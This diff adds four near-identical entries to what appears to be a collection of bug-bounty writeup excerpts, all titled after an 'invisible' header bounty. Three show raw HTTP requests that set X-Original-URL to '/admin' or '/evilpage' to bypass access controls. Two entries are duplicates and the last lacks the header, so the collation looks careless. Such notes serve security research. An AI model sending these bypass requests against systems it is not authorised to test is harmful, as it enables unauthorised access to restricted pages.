@@ -216,3 +216,38 @@ Cookie: _TO_AB_Testing=14
 /evidence-hygiene       → redact cookies & PII
 /report-writing         → CVSS 3.1, impact-first, PoC
 ```
+
+## 21. How I Turned an “Invisible” Header into a $$$ Bug Bounty!
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET / HTTP/1.1
+Host: target.com
+X-Original-URL: /admin
+```
+
+## 22. How I Turned an “Invisible” Header into a $$$ Bug Bounty!
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET / HTTP/1.1
+Host: target.com
+X-Original-URL: /evilpage
+```
+
+## 23. How I Turned an “Invisible” Header into a $$$ Bug Bounty!
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET / HTTP/1.1
+Host: target.com
+X-Original-URL: /evilpage
+```
+
+## 24. How I Turned an “Invisible” Header into a $$$ Bug Bounty!
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET / HTTP/1.1
+Host: target.com
+```
